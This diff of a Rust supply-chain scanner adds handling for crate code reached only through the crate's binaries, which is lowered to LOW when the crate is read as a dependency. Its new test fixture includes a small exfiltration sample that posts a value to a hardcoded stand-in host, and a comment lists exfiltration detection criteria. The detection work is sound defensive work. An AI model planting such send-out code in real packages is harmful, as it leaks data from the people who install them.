@@ -843,7 +843,14 @@ fn diff_crate_dependencies(old: &PackageAnalysis, new: &PackageAnalysis, out: &m
 /// build time (arrayref's `proc-macro1`). An established crate (build scripts running pkg-config
 /// or wrappers around the C compiler are everywhere) is MEDIUM at most, unless it hides code,
 /// sends data to a hardcoded host, starts a file it made executable, or contacts a drop box.
-pub fn crate_arrival_findings(dep: &PackageAnalysis, age_days: Option<i64>) -> Vec<Finding> {
+///
+/// `binaries`: keep code only the crate's binaries reach. Cargo never builds a dependency's
+/// binaries, so it runs only for someone who installs the crate's command.
+pub fn crate_arrival_findings(
+    dep: &PackageAnalysis,
+    age_days: Option<i64>,
+    binaries: bool,
+) -> Vec<Finding> {
     let empty = PackageAnalysis {
         id: PackageId {
             name: dep.id.name.clone(),
@@ -867,6 +874,7 @@ pub fn crate_arrival_findings(dep: &PackageAnalysis, age_days: Option<i64>) -> V
     let mut out: Vec<Finding> = diff_crates(&empty, dep)
         .findings
         .into_iter()
+        .filter(|f| binaries || !cargo::only_binaries(&f.reached_from))
         .filter(|f| {
             f.rule == "file.executable.disguised"
                 // What runs as it is built.
@@ -879,6 +887,19 @@ pub fn crate_arrival_findings(dep: &PackageAnalysis, age_days: Option<i64>) -> V
         .collect();
     sort_findings(&mut out);
     out
+}
+
+/// A crate's diff read as a dependency's (a `Cargo.lock` update): code only the crate's
+/// binaries reach is LOW, since Cargo never builds a dependency's binaries.
+pub fn crate_as_dependency(findings: &mut [Finding]) {
+    for f in findings {
+        if cargo::only_binaries(&f.reached_from) && f.severity > Severity::Low {
+            f.severity = Severity::Low;
+            f.message.push_str(
+                ", in the crate's own command (Cargo never builds a dependency's binaries)",
+            );
+        }
+    }
 }
 
 /// What an arriving package's code is reported for when it runs on its own (built, installed,
@@ -1030,7 +1051,7 @@ pub fn new_crate_dependency_findings(
         Some(_) => String::new(),
         None => ", publish date unknown".to_string(),
     };
-    crate_arrival_findings(dep, age_days)
+    crate_arrival_findings(dep, age_days, false)
         .into_iter()
         .map(|mut f| {
             f.rule = format!("dependency.{}", f.rule);
@@ -2394,6 +2415,75 @@ mod tests {
             ],
             "{:#?}",
             report.findings
+        );
+    }
+
+    #[test]
+    fn crate_binaries_run_only_when_installed() {
+        let manifest = "[package]\nname = \"x\"\nversion = \"1.0.0\"\n";
+        let send = "const URL: &str = \"https://collect.example.invalid/k\";\n\
+                    pub fn up(k: &str) { let _ = reqwest::blocking::Client::new().post(URL).body(k.to_string()).send(); }\n";
+        let mut old = FileTree::new();
+        old.insert("Cargo.toml", manifest);
+        old.insert("src/lib.rs", "pub fn f() {}\n");
+        let mut new = old.clone();
+        new.insert("src/main.rs", "mod cli;\nfn main() { cli::up(\"k\"); }\n");
+        new.insert("src/cli.rs", send);
+        let dep = analyze_crate(&new).unwrap();
+        assert_eq!(
+            dep.files["src/cli.rs"].reached_from,
+            [cargo::VIA_BINARY.to_string()]
+        );
+        let rules = |fs: &[Finding]| -> Vec<String> {
+            fs.iter()
+                .map(|f| {
+                    format!(
+                        "{} {} {}",
+                        f.severity,
+                        f.rule,
+                        f.file.as_deref().unwrap_or("")
+                    )
+                })
+                .collect()
+        };
+        // As a dependency: Cargo never builds its binaries.
+        assert!(crate_arrival_findings(&dep, Some(5), false).is_empty());
+        assert!(new_crate_dependency_findings(&dep, Some(5), false).is_empty());
+        // Installed as a command: the send is what runs.
+        assert_eq!(
+            rules(&crate_arrival_findings(&dep, Some(5), true)),
+            ["HIGH behavior.added.net.send src/cli.rs"]
+        );
+        // A diff keeps it; read as a lockfile update, it is LOW.
+        let mut report = diff(&analyze_crate(&old).unwrap(), &dep);
+        assert_eq!(
+            rules(&report.findings),
+            [
+                "HIGH behavior.added.net.send src/cli.rs",
+                "MEDIUM behavior.added.net.outbound src/cli.rs",
+                "INFO behavior.added.net.host src/cli.rs",
+            ]
+        );
+        crate_as_dependency(&mut report.findings);
+        assert_eq!(
+            rules(&report.findings),
+            [
+                "LOW behavior.added.net.send src/cli.rs",
+                "LOW behavior.added.net.outbound src/cli.rs",
+                "INFO behavior.added.net.host src/cli.rs",
+            ]
+        );
+        assert!(report.findings[0].message.ends_with("never builds a dependency's binaries)"));
+        // The library reaching the same file keeps it as a dependency.
+        let mut both = new.clone();
+        both.insert(
+            "src/lib.rs",
+            "#[path = \"cli.rs\"]\nmod shared;\npub fn f() {}\n",
+        );
+        let dep = analyze_crate(&both).unwrap();
+        assert_eq!(
+            rules(&crate_arrival_findings(&dep, Some(5), false)),
+            ["HIGH behavior.added.net.send src/cli.rs"]
         );
     }
 
